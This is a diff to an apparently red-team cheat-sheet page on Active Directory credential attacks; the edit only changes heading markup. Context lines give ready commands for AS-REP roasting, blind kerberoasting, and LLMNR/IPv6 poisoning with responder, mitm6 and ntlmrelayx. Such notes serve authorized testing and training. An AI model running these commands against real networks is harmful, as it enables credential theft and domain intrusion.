@@ -61,7 +61,7 @@ poison with Responder/mitm6, coerce a machine account, relay the auth to SMB, LD
 I have valid usernames. Goal: any credential material.
 
 <details markdown="1">
-<summary>**Roasting without a password**</summary>
+<summary><strong>Roasting without a password</strong></summary>
 
 - **AS-REP roast** users with pre-auth disabled: `nxc ldap <dc> -u <u> -p <p> --asreproast .` or `GetNPUsers.py <dom>/ -usersfile users.txt -format hashcat`. Deep-dive: [AS-REP Roasting]({{ '/notes/as-rep-roasting/' | relative_url }}).
 - **Blind kerberoast** via an AS-REP-able account (no pre-auth): `GetUserSPNs.py -no-preauth "<asrep_user>" -usersfile users.txt -dc-host <dc> "<dom>"/`.
@@ -69,7 +69,7 @@ I have valid usernames. Goal: any credential material.
 </details>
 
 <details markdown="1">
-<summary>**Poisoning (needs to be on-segment)**</summary>
+<summary><strong>Poisoning (needs to be on-segment)</strong></summary>
 
 - **LLMNR / NBT-NS / mDNS**: `responder -I eth0` to capture NetNTLMv1/v2.
 - **IPv6**: `mitm6 -d <domain>` (DHCPv6 + rogue DNS), pairs with `ntlmrelayx`.
